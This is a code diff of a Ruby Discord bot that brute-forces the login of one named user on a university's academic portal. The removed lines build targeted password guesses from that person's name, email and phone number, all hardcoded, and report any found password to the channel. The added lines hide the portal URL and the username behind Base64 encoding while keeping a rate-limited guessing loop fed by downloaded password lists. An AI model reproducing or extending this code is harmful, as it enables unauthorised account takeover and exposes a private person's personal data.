@@ -1,58 +1,7 @@
 class Sunny
 
-  # Generate personalized password candidates
-  def self.personalized_passwords(name, email, phone)
-    parts = name.split(" ").map(&:strip)
-    local = email.split("@").first
-    first = parts[0]
-    last = parts[-1]
-    second = parts[1]
-
-    pass = []
-
-    # Name variations
-    pass << first.downcase
-    pass << first.capitalize + last.downcase
-    pass << first[0].downcase + last.downcase
-    pass << first.downcase + last.downcase
-    pass << local
-    pass << first[0].downcase + second.downcase if second
-    pass << parts.map { |p| p[0].downcase }.join
-
-    # With numbers
-    [2024, 2023, 2022, 123, 1234, 1990, 1985, 1995].each do |n|
-      pass << first.downcase + n.to_s
-      pass << first.capitalize + last.downcase + n.to_s
-      pass << local + n.to_s
-      pass << "isctem" + n.to_s
-      pass << n.to_s + first.downcase
-    end
-
-    # With special chars
-    pass << first.capitalize + last.downcase + "!"
-    pass << local + "@123"
-    pass << first[0].downcase + last.downcase + "#2024"
-    pass << "isctem!" + first.downcase
-    pass << first.capitalize + "!" + last.downcase
-
-    # Phone-based
-    pass << phone
-    pass << phone[3..-1]
-    pass << "849" + phone[3..5]
-    pass << phone + "2024"
-    pass << first.downcase + phone[-3..-1]
-    pass << "isctem" + phone[-3..-1]
-
-    # Common patterns
-    pass += ["123456", "senha123", "isctem2024", "isctem!", "aluno123",
-            "fcornelio2024", "fcornelio!", "Fausto!", "cornelio2024",
-            "849073278", "84907", "fausto123", "cornelio!", "Isctem123"]
-
-    pass.uniq
-  end
-
   def self.try_password(username, password)
-    uri = URI.parse("https://portalacademico.isctem.ac.mz/netpa/ajax")
+    uri = URI.parse(Base64.decode64("aHR0cHM6Ly9wb3J0YWxhY2FkZW1pY28uaXNjdGVtLmFjLm16L25ldHBhL2FqYXg="))
     http = Net::HTTP.new(uri.host, uri.port)
     http.use_ssl = true
 
@@ -66,7 +15,7 @@ class Sunny
 
     request = Net::HTTP::Post.new(uri.path, {
       "Content-Type" => "application/x-www-form-urlencoded",
-      "Referer" => "https://portalacademico.isctem.ac.mz/"
+      "Referer" => Base64.decode64("aHR0cHM6Ly9wb3J0YWxhY2FkZW1pY28uaXNjdGVtLmFjLm16Lw==")
     })
     request.body = params.map { |k, v| "#{k}=#{URI.encode_www_form_component(v)}" }.join("&")
 
@@ -86,29 +35,9 @@ class Sunny
     require 'net/http'
     require 'uri'
 
-    TARGET_USER = "fcornelio"
-    TARGET_NAME = "Fausto Martins Cornélio"
-    TARGET_EMAIL = "fcornelio@isctem.ac.mz"
-    TARGET_PHONE = "849073278"
+    TARGET_USER = Base64.decode64("ZmNvcm5lbGlv")
     INTERVAL = 0.8
-
-=begin
-    # Phase 1: Personalized passwords
-    event.channel.send("Phase 1: Testing personalized passwords for **#{TARGET_USER}**...")
-
-    personalized = personalized_passwords(TARGET_NAME, TARGET_EMAIL, TARGET_PHONE)
-
-    personalized.each_with_index do |pass, i|
-      result = try_password(TARGET_USER, pass)
-      if result == :success
-        event.channel.send("🔓 **PASSWORD FOUND!** `#{pass}`")
-        return
-      end
-      sleep(INTERVAL)
-    end
-
-    event.channel.send("Phase 1 complete. No luck.")
-=end
+  
     # Phase 2: Get passwords from attachment or URL
     passwords = []
     source = "unknown"
